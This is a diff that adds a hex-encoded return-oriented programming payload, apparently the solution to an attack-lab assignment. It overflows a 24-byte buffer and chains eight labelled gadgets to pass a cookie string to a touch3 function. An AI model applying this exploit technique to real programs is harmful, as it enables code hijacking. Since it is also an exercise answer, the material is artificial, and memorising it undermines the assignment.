@@ -1,0 +1,15 @@
+00 00 00 00 00 00 00 00  /* Buffer: 24 bytes */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+13 1e 40 00 00 00 00 00   /* gadget 1: popq %rax; ret @ 0x401e13 */
+20 00 00 00 00 00 00 00   /* offset K = 0x20, popped into %rax */
+e6 1e 40 00 00 00 00 00   /* gadget 2: movl %eax,%edx; ret @ 0x401ee6 */
+06 1f 40 00 00 00 00 00   /* gadget 3: movl %edx,%ecx; ret @ 0x401f06 */
+78 1e 40 00 00 00 00 00   /* gadget 4: movl %ecx,%esi; ret @ 0x401e78 */
+72 1e 40 00 00 00 00 00   /* gadget 5: movq %rsp,%rax; ret @ 0x401e72 */
+24 1e 40 00 00 00 00 00   /* gadget 6: movq %rax,%rdi; ret @ 0x401e24 */
+43 1e 40 00 00 00 00 00   /* gadget 7: add_xy (lea);ret @ 0x401e43 */
+24 1e 40 00 00 00 00 00   /* gadget 8: movq %rax,%rdi; ret @ 0x401e24 */
+6a 1d 40 00 00 00 00 00  /* touch3 @ 0x401d6a */
+37 61 63 65 38 63 35 34  /* "7ace8c54\0" */
+00
